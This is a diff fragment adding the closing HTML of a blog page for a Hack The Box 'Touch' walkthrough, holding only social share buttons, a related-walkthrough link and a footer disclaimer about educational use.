+<section class="share-section" aria-labelledby="share-title">
+    <h2 id="share-title"><i class="fas fa-share-alt" aria-hidden="true"></i> Share This Write-up</h2>
+    <p>Found an interesting vulnerability or want to discuss it? Share this article with other security professionals:</p>
+    <div class="share-buttons">
+        <a href="https://twitter.com/intent/tweet?text=HTB%20Season%2012%3A%20Touch%20%E2%80%94%20Full%20Walkthrough&url=https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Ftouch_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn twitter"><i class="fab fa-x-twitter" aria-hidden="true"></i> X (Twitter)<span class="sr-only"> (opens in new tab)</span></a>
+        <a href="https://www.linkedin.com/sharing/share-offsite/?url=https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Ftouch_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn linkedin"><i class="fab fa-linkedin-in" aria-hidden="true"></i> LinkedIn<span class="sr-only"> (opens in new tab)</span></a>
+        <a href="https://api.whatsapp.com/send?text=HTB%20Season%2012%3A%20Touch%20%E2%80%94%20Full%20Walkthrough%20-%20https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Ftouch_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn whatsapp"><i class="fab fa-whatsapp" aria-hidden="true"></i> WhatsApp<span class="sr-only"> (opens in new tab)</span></a>
+        <button type="button" class="btn share-btn copy" data-copy>
+            <i class="fas fa-link" aria-hidden="true"></i> <span class="copy-label" data-done="Copied!" aria-live="polite">Copy Link</span>
+        </button>
+    </div>
+</section>
+
+
+<aside class="related-section" aria-labelledby="related-title">
+    <h2 id="related-title"><i class="fas fa-link" aria-hidden="true"></i> Related Content</h2>
+    <div class="card-grid">
+        
+        <article class="card">
+            <span class="category-badge">BOOT2ROOT</span>
+            <h3><a class="card-link" href="/writeups/layover_writeup/">HTB Season 12: Layover — Full Walkthrough</a></h3>
+        </article>
+        
+    </div>
+</aside>
+
+
+            </div>
+        </main>
+
+        <footer class="main-footer">
+            <p class="disclaimer"><strong class="warn">Disclaimer:</strong> All information, techniques, and Proof of Concept (PoC) on this website are intended solely for educational and security research purposes. The author is not responsible for any misuse of this information.</p>
+            <p class="copyright">&copy; 2026 Reylucha Biel / Cybersecurity Journey. All rights reserved.</p>
+        </footer>
+    </div>
+</body>
+</html>
